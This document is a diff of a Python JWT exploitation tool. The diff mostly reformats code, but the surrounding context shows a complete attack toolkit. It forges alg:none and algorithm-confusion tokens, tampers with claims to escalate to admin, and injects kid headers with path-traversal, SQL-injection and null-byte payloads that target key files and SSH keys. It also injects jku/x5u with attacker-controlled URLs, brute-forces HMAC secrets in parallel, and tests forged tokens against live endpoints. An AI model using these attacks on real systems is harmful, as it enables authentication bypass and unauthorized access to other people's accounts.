@@ -14,21 +14,19 @@ Detects and exploits common JWT vulnerabilities:
   - Live token validation against HTTP endpoints
 """
 
+import argparse
 import base64
+import concurrent.futures
 import hashlib
 import hmac
 import json
 import sys
-import argparse
 import time
-import os
-import urllib.request
 import urllib.error
-import concurrent.futures
-from typing import Optional
-
+import urllib.request
 
 # ─── Base64url helpers ────────────────────────────────────────────────────────
+
 
 def b64url_decode(s: str) -> bytes:
     s = s.replace("-", "+").replace("_", "/")
@@ -44,17 +42,18 @@ def b64url_encode(b: bytes) -> str:
 
 # ─── JWT decode ───────────────────────────────────────────────────────────────
 
+
 def decode_jwt(token: str) -> tuple[dict, dict, bytes]:
     parts = token.strip().split(".")
     if len(parts) != 3:
         raise ValueError(f"Expected 3 JWT parts, got {len(parts)}")
-    header  = json.loads(b64url_decode(parts[0]))
+    header = json.loads(b64url_decode(parts[0]))
     payload = json.loads(b64url_decode(parts[1]))
-    sig     = b64url_decode(parts[2])
+    sig = b64url_decode(parts[2])
     return header, payload, sig
 
 
-def encode_jwt(header: dict, payload: dict, secret: Optional[str] = None) -> str:
+def encode_jwt(header: dict, payload: dict, secret: str | None = None) -> str:
     h = b64url_encode(json.dumps(header, separators=(",", ":")).encode())
     p = b64url_encode(json.dumps(payload, separators=(",", ":")).encode())
     signing_input = f"{h}.{p}".encode()
@@ -76,6 +75,7 @@ def encode_jwt(header: dict, payload: dict, secret: Optional[str] = None) -> str
 
 
 # ─── Attacks (original) ───────────────────────────────────────────────────────
+
 
 def attack_alg_none(token: str) -> list[dict]:
     """Strip signature, set alg to none — bypasses signature verification."""
@@ -100,7 +100,7 @@ def attack_rs256_hs256(token: str, public_key_pem: str) -> dict:
     return {"attack": "RS256->HS256 confusion", "token": forged}
 
 
-def attack_claim_tamper(token: str, secret: Optional[str], patches: dict) -> dict:
+def attack_claim_tamper(token: str, secret: str | None, patches: dict) -> dict:
     """Modify payload claims and re-sign (or unsign if no secret)."""
     header, payload, _ = decode_jwt(token)
     payload.update(patches)
@@ -112,7 +112,7 @@ def attack_claim_tamper(token: str, secret: Optional[str], patches: dict) -> dic
     return {"attack": "claim_tamper", "patches": patches, "token": forged}
 
 
-def attack_kid_injection(token: str, secret: Optional[str], payload_type: str) -> dict:
+def attack_kid_injection(token: str, secret: str | None, payload_type: str) -> dict:
     """
     Inject malicious 'kid' header values:
       - path_traversal: load /dev/null as key -> empty HMAC secret
@@ -121,8 +121,8 @@ def attack_kid_injection(token: str, secret: Optional[str], payload_type: str) -
     header, payload, _ = decode_jwt(token)
     payloads = {
         "path_traversal": "../../../../dev/null",
-        "sql_injection":  "' UNION SELECT 'attacker_key' -- -",
-        "null_byte":      "key\x00.pem",
+        "sql_injection": "' UNION SELECT 'attacker_key' -- -",
+        "null_byte": "key\x00.pem",
     }
     kid_val = payloads.get(payload_type, payload_type)
     h = dict(header, kid=kid_val)
@@ -133,11 +133,15 @@ def attack_kid_injection(token: str, secret: Optional[str], payload_type: str) -
     return {"attack": f"kid_injection:{payload_type}", "kid": kid_val, "token": forged}
 
 
-def brute_hmac(token: str, wordlist_path: str) -> Optional[dict]:
+def brute_hmac(token: str, wordlist_path: str) -> dict | None:
     """Try wordlist to recover HMAC secret (single-threaded)."""
     header, payload, sig = decode_jwt(token)
     alg = header.get("alg", "").upper()
-    hmac_algos = {"HS256": hashlib.sha256, "HS384": hashlib.sha384, "HS512": hashlib.sha512}
+    hmac_algos = {
+        "HS256": hashlib.sha256,
+        "HS384": hashlib.sha384,
+        "HS512": hashlib.sha512,
+    }
     if alg not in hmac_algos:
         print(f"[!] alg={alg} is not HMAC-based — brute force not applicable")
         return None
@@ -163,6 +167,7 @@ def brute_hmac(token: str, wordlist_path: str) -> Optional[dict]:
 
 
 # ─── NEW: jku / x5u Injection ─────────────────────────────────────────────────
+
 
 def _make_example_jwk_set(kid: str = "attacker-key") -> dict:
     """
@@ -264,7 +269,8 @@ def attack_x5u_injection(token: str, attacker_url: str) -> dict:
 
 # ─── NEW: kid_paths — Extended kid injection with 15+ paths ───────────────────
 
-def attack_kid_paths(token: str, secret: Optional[str] = None) -> list[dict]:
+
+def attack_kid_paths(token: str, secret: str | None = None) -> list[dict]:
     """
     Extended kid injection: enumerate 15+ path/SQL/null-byte variants.
     Each variant uses a different kid value; path-based ones sign with empty secret,
@@ -275,39 +281,39 @@ def attack_kid_paths(token: str, secret: Optional[str] = None) -> list[dict]:
 
     path_variants = [
         # Classic null-device (empty key)
-        ("/dev/null",                          ""),
-        ("../../../../dev/null",               ""),
+        ("/dev/null", ""),
+        ("../../../../dev/null", ""),
         # Process file descriptors (Linux)
-        ("/proc/self/fd/0",                    ""),
-        ("/proc/self/environ",                 ""),
+        ("/proc/self/fd/0", ""),
+        ("/proc/self/environ", ""),
         # Common key file locations
-        ("/etc/ssl/private/server.key",        secret or ""),
+        ("/etc/ssl/private/server.key", secret or ""),
         ("/etc/ssl/private/ssl-cert-snakeoil.key", secret or ""),
         ("/etc/ssl/certs/ca-certificates.crt", secret or ""),
-        ("/app/keys/private.pem",              secret or ""),
-        ("/app/config/secret.key",             secret or ""),
-        ("/var/www/html/key.pem",              secret or ""),
-        ("/home/app/.ssh/id_rsa",              secret or ""),
-        ("/root/.ssh/id_rsa",                  secret or ""),
-        ("/tmp/key.pem",                       secret or ""),
+        ("/app/keys/private.pem", secret or ""),
+        ("/app/config/secret.key", secret or ""),
+        ("/var/www/html/key.pem", secret or ""),
+        ("/home/app/.ssh/id_rsa", secret or ""),
+        ("/root/.ssh/id_rsa", secret or ""),
+        ("/tmp/key.pem", secret or ""),
         # Null-byte tricks (terminate path early)
-        ("/dev/null\x00",                      ""),
-        ("keys/secret\x00.json",              ""),
+        ("/dev/null\x00", ""),
+        ("keys/secret\x00.json", ""),
     ]
 
     sql_variants = [
         # MySQL / MariaDB
-        ("' UNION SELECT 'secret'-- -",       "secret"),
-        ("' UNION SELECT 'secret',NULL-- -",  "secret"),
-        ("x' OR '1'='1",                      secret or ""),
+        ("' UNION SELECT 'secret'-- -", "secret"),
+        ("' UNION SELECT 'secret',NULL-- -", "secret"),
+        ("x' OR '1'='1", secret or ""),
         # MSSQL
-        ("'; SELECT 'secret'--",              "secret"),
-        ("x'; WAITFOR DELAY '0:0:5'--",       secret or ""),
+        ("'; SELECT 'secret'--", "secret"),
+        ("x'; WAITFOR DELAY '0:0:5'--", secret or ""),
         # PostgreSQL
-        ("' UNION SELECT 'secret'::text--",   "secret"),
+        ("' UNION SELECT 'secret'::text--", "secret"),
         # Generic
-        ("1 OR 1=1",                          secret or ""),
-        ("../keys/' UNION SELECT NULL--",     secret or ""),
+        ("1 OR 1=1", secret or ""),
+        ("../keys/' UNION SELECT NULL--", secret or ""),
     ]
 
     results = []
@@ -315,35 +321,52 @@ def attack_kid_paths(token: str, secret: Optional[str] = None) -> list[dict]:
     for kid_val, sign_secret in path_variants:
         h = dict(header, kid=kid_val)
         try:
-            forged = encode_jwt(h, payload, secret=sign_secret if header.get("alg", "none").upper() != "NONE" else None)
+            forged = encode_jwt(
+                h,
+                payload,
+                secret=sign_secret
+                if header.get("alg", "none").upper() != "NONE"
+                else None,
+            )
         except ValueError:
             forged = encode_jwt(h, payload, secret=None)
-        results.append({
-            "attack": "kid_path_enum",
-            "variant": "path",
-            "kid": kid_val,
-            "sign_secret": repr(sign_secret),
-            "token": forged,
-        })
+        results.append(
+            {
+                "attack": "kid_path_enum",
+                "variant": "path",
+                "kid": kid_val,
+                "sign_secret": repr(sign_secret),
+                "token": forged,
+            }
+        )
 
     for kid_val, sign_secret in sql_variants:
         h = dict(header, kid=kid_val)
         try:
-            forged = encode_jwt(h, payload, secret=sign_secret if header.get("alg", "none").upper() != "NONE" else None)
+            forged = encode_jwt(
+                h,
+                payload,
+                secret=sign_secret
+                if header.get("alg", "none").upper() != "NONE"
+                else None,
+            )
         except ValueError:
             forged = encode_jwt(h, payload, secret=None)
-        results.append({
-            "attack": "kid_path_enum",
-            "variant": "sql",
-            "kid": kid_val,
-            "sign_secret": repr(sign_secret),
-            "token": forged,
-        })
+        results.append(
+            {
+                "attack": "kid_path_enum",
+                "variant": "sql",
+                "kid": kid_val,
+                "sign_secret": repr(sign_secret),
+                "token": forged,
+            }
+        )
 
     return results
 
 
 # ─── NEW: Parallel brute-force ─────────────────────────────────────────────────
+
 
 def _chunk_worker(args_tuple):
     """
@@ -367,7 +390,9 @@ def _chunk_worker(args_tuple):
     return None
 
 
-def brute_hmac_parallel(token: str, wordlist_path: str, workers: int = 4) -> Optional[dict]:
+def brute_hmac_parallel(
+    token: str, wordlist_path: str, workers: int = 4
+) -> dict | None:
     """
     Parallel brute-force using ProcessPoolExecutor.
     Chunks the wordlist across workers; reports progress every ~5 seconds.
@@ -375,9 +400,16 @@ def brute_hmac_parallel(token: str, wordlist_path: str, workers: int = 4) -> Opt
     """
     header, payload, sig = decode_jwt(token)
     alg = header.get("alg", "").upper()
-    hmac_algos = {"HS256": hashlib.sha256, "HS384": hashlib.sha384, "HS512": hashlib.sha512}
+    hmac_algos = {
+        "HS256": hashlib.sha256,
+        "HS384": hashlib.sha384,
+        "HS512": hashlib.sha512,
+    }
     if alg not in hmac_algos:
-        print(f"[!] alg={alg} is not HMAC-based — brute force not applicable", file=sys.stderr)
+        print(
+            f"[!] alg={alg} is not HMAC-based — brute force not applicable",
+            file=sys.stderr,
+        )
         return None
 
     parts = token.strip().split(".")
@@ -416,7 +448,9 @@ def brute_hmac_parallel(token: str, wordlist_path: str, workers: int = 4) -> Opt
                     exhausted = True
 
                 if chunk:
-                    fut = executor.submit(_chunk_worker, (signing_input_b64, sig_hex, alg, chunk))
+                    fut = executor.submit(
+                        _chunk_worker, (signing_input_b64, sig_hex, alg, chunk)
+                    )
                     futures[fut] = len(chunk)
                     chunk = []
                 else:
@@ -437,7 +471,11 @@ def brute_hmac_parallel(token: str, wordlist_path: str, workers: int = 4) -> Opt
                 total_tried += count
                 found = fut.result()
                 if found is not None:
-                    result = {"attack": "brute_force_parallel", "secret": found, "candidates_tried": total_tried}
+                    result = {
+                        "attack": "brute_force_parallel",
+                        "secret": found,
+                        "candidates_tried": total_tried,
+                    }
                     # Cancel remaining futures
                     for remaining in list(futures.keys()):
                         remaining.cancel()
@@ -449,7 +487,10 @@ def brute_hmac_parallel(token: str, wordlist_path: str, workers: int = 4) -> Opt
             if now - last_report >= 5.0:
                 elapsed = now - start_time
                 rate = total_tried / elapsed if elapsed > 0 else 0
-                print(f"  [brute-parallel] {total_tried:,} tried, {rate:.0f}/s, {workers} workers", file=sys.stderr)
+                print(
+                    f"  [brute-parallel] {total_tried:,} tried, {rate:.0f}/s, {workers} workers",
+                    file=sys.stderr,
+                )
                 last_report = now
 
             if result:
@@ -459,14 +500,18 @@ def brute_hmac_parallel(token: str, wordlist_path: str, workers: int = 4) -> Opt
 
     if result is None:
         elapsed = time.time() - start_time
-        print(f"[!] Secret not found. Tried {total_tried:,} candidates in {elapsed:.1f}s", file=sys.stderr)
+        print(
+            f"[!] Secret not found. Tried {total_tried:,} candidates in {elapsed:.1f}s",
+            file=sys.stderr,
+        )
 
     return result
 
 
 # ─── NEW: Claim escalation — auto-generate privilege escalation variants ───────
 
-def attack_claim_escalation(token: str, secret: Optional[str] = None) -> list[dict]:
+
+def attack_claim_escalation(token: str, secret: str | None = None) -> list[dict]:
     """
     Auto-generate privilege escalation variants by trying all common admin claim patterns.
     Each variant patches one or more claims; tokens are signed with the provided secret
@@ -514,16 +559,19 @@ def attack_claim_escalation(token: str, secret: Optional[str] = None) -> list[di
             forged = encode_jwt(header, patched_payload, secret=secret)
         except ValueError:
             forged = encode_jwt(dict(header, alg="none"), patched_payload, secret=None)
-        results.append({
-            "attack": "claim_escalation",
-            "patches": patches,
-            "token": forged,
-        })
+        results.append(
+            {
+                "attack": "claim_escalation",
+                "patches": patches,
+                "token": forged,
+            }
+        )
 
     return results
 
 
 # ─── NEW: validate_token — test forged token against live endpoint ─────────────
+
 
 def validate_token(
     token: str,
@@ -558,6 +606,7 @@ def validate_token(
 
 # ─── Output helpers ───────────────────────────────────────────────────────────
 
+
 def print_decoded(token: str) -> None:
     header, payload, sig = decode_jwt(token)
     print("\n-- Header ------------------------------------------")
@@ -589,7 +638,7 @@ def _print_results(results: list[dict]) -> None:
                 print(f"    {k}: {v}")
 
 
-def _run_all_attacks(token: str, args, test_url: Optional[str] = None) -> list[dict]:
+def _run_all_attacks(token: str, args, test_url: str | None = None) -> list[dict]:
     """Run all requested attacks on a single token; optionally validate results."""
     results = []
 
@@ -639,7 +688,10 @@ def _run_all_attacks(token: str, args, test_url: Optional[str] = None) -> list[d
 
     if getattr(args, "brute_parallel", None):
         workers = getattr(args, "workers", 4)
-        print(f"[*] Parallel brute-force {args.brute_parallel} ({workers} workers)...", file=sys.stderr)
+        print(
+            f"[*] Parallel brute-force {args.brute_parallel} ({workers} workers)...",
+            file=sys.stderr,
+        )
         found = brute_hmac_parallel(token, args.brute_parallel, workers=workers)
         if found:
             results.append(found)
@@ -660,6 +712,7 @@ def _run_all_attacks(token: str, args, test_url: Optional[str] = None) -> list[d
 
 
 # ─── CLI ──────────────────────────────────────────────────────────────────────
+
 
 def main() -> None:
     parser = argparse.ArgumentParser(
@@ -709,34 +762,82 @@ Examples:
     )
     parser.add_argument("--token", metavar="JWT")
     parser.add_argument("--decode", metavar="JWT", help="Decode and print JWT fields")
-    parser.add_argument("--alg-none", action="store_true", help="alg:none signature bypass")
-    parser.add_argument("--rs256-hs256", metavar="PUBKEY_PEM", help="RS256->HS256 confusion attack")
-    parser.add_argument("--tamper", metavar="JSON", help='Claim patches as JSON e.g. \'{"role":"admin"}\'')
+    parser.add_argument(
+        "--alg-none", action="store_true", help="alg:none signature bypass"
+    )
+    parser.add_argument(
+        "--rs256-hs256", metavar="PUBKEY_PEM", help="RS256->HS256 confusion attack"
+    )
+    parser.add_argument(
+        "--tamper",
+        metavar="JSON",
+        help='Claim patches as JSON e.g. \'{"role":"admin"}\'',
+    )
     parser.add_argument("--secret", metavar="SECRET", help="HMAC secret for re-signing")
-    parser.add_argument("--kid", metavar="TYPE",
-                        choices=["path_traversal", "sql_injection", "null_byte"],
-                        help="kid header injection type")
-    parser.add_argument("--brute", metavar="WORDLIST", help="Brute-force HMAC secret from wordlist (single-threaded)")
-    parser.add_argument("--brute-parallel", metavar="WORDLIST",
-                        help="Parallel brute-force using ProcessPoolExecutor")
-    parser.add_argument("--workers", type=int, default=4,
-                        help="Number of worker processes for --brute-parallel (default: 4)")
-    parser.add_argument("--attack", metavar="TYPE",
-                        choices=["jku", "x5u", "kid_paths", "escalate"],
-                        help="Extended attack type: jku, x5u, kid_paths, escalate")
-    parser.add_argument("--attacker-url", metavar="URL",
-                        help="Attacker-controlled URL for jku/x5u injection")
-    parser.add_argument("--test-url", metavar="URL",
-                        help="Test forged tokens against this live endpoint (GET by default)")
-    parser.add_argument("--test-method", metavar="METHOD", default="GET",
-                        help="HTTP method for --test-url (default: GET)")
-    parser.add_argument("--test-header", metavar="HEADER", default="Authorization",
-                        help="HTTP header name for token (default: Authorization)")
-    parser.add_argument("--test-prefix", metavar="PREFIX", default="Bearer ",
-                        help="Token prefix in header value (default: 'Bearer ')")
-    parser.add_argument("--batch", metavar="FILE",
-                        help="Read one JWT per line from FILE and run all attacks on each")
-    parser.add_argument("--json", action="store_true", dest="json_out", help="Output results as JSON")
+    parser.add_argument(
+        "--kid",
+        metavar="TYPE",
+        choices=["path_traversal", "sql_injection", "null_byte"],
+        help="kid header injection type",
+    )
+    parser.add_argument(
+        "--brute",
+        metavar="WORDLIST",
+        help="Brute-force HMAC secret from wordlist (single-threaded)",
+    )
+    parser.add_argument(
+        "--brute-parallel",
+        metavar="WORDLIST",
+        help="Parallel brute-force using ProcessPoolExecutor",
+    )
+    parser.add_argument(
+        "--workers",
+        type=int,
+        default=4,
+        help="Number of worker processes for --brute-parallel (default: 4)",
+    )
+    parser.add_argument(
+        "--attack",
+        metavar="TYPE",
+        choices=["jku", "x5u", "kid_paths", "escalate"],
+        help="Extended attack type: jku, x5u, kid_paths, escalate",
+    )
+    parser.add_argument(
+        "--attacker-url",
+        metavar="URL",
+        help="Attacker-controlled URL for jku/x5u injection",
+    )
+    parser.add_argument(
+        "--test-url",
+        metavar="URL",
+        help="Test forged tokens against this live endpoint (GET by default)",
+    )
+    parser.add_argument(
+        "--test-method",
+        metavar="METHOD",
+        default="GET",
+        help="HTTP method for --test-url (default: GET)",
+    )
+    parser.add_argument(
+        "--test-header",
+        metavar="HEADER",
+        default="Authorization",
+        help="HTTP header name for token (default: Authorization)",
+    )
+    parser.add_argument(
+        "--test-prefix",
+        metavar="PREFIX",
+        default="Bearer ",
+        help="Token prefix in header value (default: 'Bearer ')",
+    )
+    parser.add_argument(
+        "--batch",
+        metavar="FILE",
+        help="Read one JWT per line from FILE and run all attacks on each",
+    )
+    parser.add_argument(
+        "--json", action="store_true", dest="json_out", help="Output results as JSON"
+    )
     args = parser.parse_args()
 
     if args.decode:
@@ -749,12 +850,19 @@ Examples:
     if args.batch:
         try:
             with open(args.batch, "r", encoding="utf-8", errors="ignore") as bfh:
-                tokens = [line.strip() for line in bfh if line.strip() and not line.startswith("#")]
+                tokens = [
+                    line.strip()
+                    for line in bfh
+                    if line.strip() and not line.startswith("#")
+                ]
         except FileNotFoundError:
             print(f"[!] Batch file not found: {args.batch}", file=sys.stderr)
             sys.exit(1)
 
-        print(f"[*] Batch mode: {len(tokens)} token(s) loaded from {args.batch}", file=sys.stderr)
+        print(
+            f"[*] Batch mode: {len(tokens)} token(s) loaded from {args.batch}",
+            file=sys.stderr,
+        )
         all_batch_results = {}
 
         for idx, tok in enumerate(tokens, 1):
